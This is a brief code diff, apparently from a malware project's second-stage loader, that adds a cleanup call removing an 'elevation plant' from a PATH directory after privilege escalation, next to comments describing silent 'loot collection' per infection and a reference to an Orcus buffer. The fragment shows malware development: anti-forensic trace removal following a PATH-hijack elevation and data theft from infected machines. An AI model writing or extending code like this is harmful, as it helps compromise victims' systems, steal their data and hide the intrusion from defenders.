@@ -282,6 +282,9 @@ extern "C" void __stdcall Stage2Entry(StageContext* ctx) {
         SecureZeroMemory(orcusBuf.data(), orcusBuf.size());
     }
 
+    // The elevation hand-off is long over - remove its plant from the PATH dir.
+    (void)RemoveElevationPlant();
+
     // One-shot loot collection — per infection, strictly after activation.
     // Every failure inside is silent and non-blocking; the pull key must
     // still be live here, so this runs before the zeroing below.
